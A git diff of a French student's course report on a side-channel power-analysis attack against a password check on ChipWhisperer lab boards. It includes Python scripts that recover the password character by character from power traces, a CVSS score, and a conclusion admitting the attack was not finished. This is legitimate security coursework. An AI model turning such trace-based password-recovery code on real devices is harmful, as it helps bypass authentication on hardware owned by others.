@@ -86,10 +86,9 @@ bool verify_with_delay(const char *attempt, uint8_t check_index) {
 Nous aurions pu réaliser une autre injection de faute (clock glitching) mais cela n'était faisable que sur la CWLite. Nous aurions tout de même pu réaliser un Simple Power Analysis : le but étant de capturer la trame de puissance et de détecter le moment de comparaison (présent le bool exit_and_compare dans le firmware Arduino). Pour acquérir la trace , on réalise le montage vu en cours en plaçant une résistance de Shunt près de l'alimentation, puis on mesure sa tension à l'oscilloscope puis on capture la trace. Dans notre script Python, on définierait une fonction capture_trace(attempt) , qui enverrait une tentative, on arme le scope, on capture la trace avec scope.get_last_trace (on capture plusieurs traces par caractère pour moyenner et réduire le bruit 
 ```cpp
 : def capture_trace(attempt):
-    """Envoie une tentative et capture la trace de consommation"""
     target.flush()
     
-    # Envoyer la tentative
+    # Envoyer la tentative du caractère
     target.write(attempt + "\n")
     
     # Attendre le trigger et capturer
@@ -111,7 +110,7 @@ for position in range(password_length):
     
     # Tester tous les caractères possibles
     for char in charset:
-        # Construire la tentative : caractères connus + caractère testé + padding
+        # caractères connus + caractère testé + padding
         attempt = password_found + char + "X" * (password_length - position - 1)
         
         print(f"  Testing: {attempt}", end="\r")
@@ -133,7 +132,6 @@ for position in range(password_length):
             traces[char] = trace_sum / num_traces
     
     # Analyse : trouver le caractère avec la consommation la plus longue
-    # ou le pic le plus tardif
     best_char = None
     max_energy = 0
     
@@ -151,6 +149,41 @@ for position in range(password_length):
 
 print(f"\n[SUCCESS] Mot de passe complet: {password_found}")
 ```
+
+On aurait pu aussi implémenter une autre méthode, basée sur le même principe , mais codée d'une manière différente. Cette manière a pu notamment être testée par Davidson qui avait trouvé le début du mot de passe ! Je me suis donc inspiré de son code pour exposer l'attaque : 
+
+```cpp
+
+import numpy as np
+
+def recover_password(cap_pass_trace, max_len=8, start_n=126, start_n1=144):
+    guessed_pw = ""
+    n = start_n
+    n1 = start_n1
+
+    for _ in range(max_len):
+        biggest_diff = 0
+        biggest_char = '\x01'
+
+        ref_trace = cap_pass_trace(guessed_pw + "\n")[n:n1]
+
+        for ascii_code in range(33, 127):
+            c = chr(ascii_code)
+            trace = cap_pass_trace(guessed_pw + c + "\n")[n:n1]
+            diff = np.sum(np.abs(trace - ref_trace))
+
+            if diff > biggest_diff:
+                biggest_diff = diff
+                biggest_char = c
+
+        guessed_pw += biggest_char
+        n = n1
+        n1 += 10
+        print(f"Iter {_+1:2d} -> picked {repr(biggest_char):4s}  |  Mot de passe = {guessed_pw}")
+
+    return guessed_pw
+```
+
 ## Scoring 
 
 Pour réaliser le Scoring de l'attaque, je suis allé sur le site first pour réaliser le CVSS (Common Vulnerability Scoring System). Il faut premièrement réaliser le "Base Score", pour cela :
@@ -177,5 +210,12 @@ Nous obtenons finalement un **Base Score** de 6.0 (Medium) et un **Temporal Scor
     </td>
   </tr>
 </table>
-
+## Conclusion
+Voici le schéma électrique complet du circuit. Afin de finaliser le projet et faire en sorte que le trigger fonctionne correctement, comme vous me l'avez expliqué ce matin, il aurait donc fallu connecter l'alimentation du mofset sur le Header "Glitch" présent sur la CWNano, sur la pin du milieu et la pin sur celui de gauche. Avec ce montage et sans connecter la pin du milieu du header du Glitch à la base du mofset. 
+Je n'ai pas pu finir le projet par manque sûrement de temps, mais peut être qu'un peu plus de travail personnel m'aurait permis de plus me documenter et ainsi de réussir l'attaque. J'ai néanmoins adoré ce projet pour plusieurs raisons : 
+1. Le fait d'être seul dans ce projet m'a permis de discuter avec toutes les personnes de la classe, pour trouver des solutions et avancer ensemble. Cela paraît assez paradoxal, mais ce projet m'a réellement permis d'apprendre à connaître mes camarades de Master davantage , contrairement aux autres projets de 5ème année qui sont souvent par groupe de 3 et qui nous oblige à discuter essentiellement avec notre groupe (ce qui est tout à fait normal :)). 
+2. Ce projet est très complet : d'une part il couvre tous les aspects vus en cours (attack tree, contre mesures, fault injection pour ma part, power analysis pour le second attack vector) et donc il demande d'être au point sur des aspects tantôt pratique tantôt théoriques. Cela est très important car il permet de comprendre de A à Z tout ce qu'on réalise et donc de pouvoir le reproduire et l'expliquer concrètement. il a fallu être au point autant sur le côté software que le côté hardware, ce qui développe forcément nos compétences d'ingénieur
+3. Le déroulement était très bien réalisé, nous avons eu des séances d'autonomnie qui nous permettaient de réfléchir par soi même, rencontrer des chemins sans issues et les séances avec vous nous ont permis toutes les questions auxquelles nous n'avions pas la réponse. Cette dualité rend le projet très équilibré.
+4. Et dernièrement je tenais à vous remercier pour les 4 premiers cours que vous nous aviez donné, et sur la supervision du projet. Vous avez été très pédagogue et m'avez donné réellement envi d'approfondir mes connaissances dans le domaine de la cybersécurité,  car je suis réellement frustré de ne pas être allé au bout !! Mais bon au moins aujourd'hui je serai apte à cracker un mot de passe ou le digicode d'une porte ou encore mieux : une brosse à dent connectée ! :)
+<h3 align="center">Figure 4 : Schéma électrique complet pour reproduire l'attaque</h3>
 <img width="2120" height="1080" alt="embedded_schema" src="https://github.com/user-attachments/assets/db980ad9-e9f1-4e13-a3d1-3c96c3846bd7" />
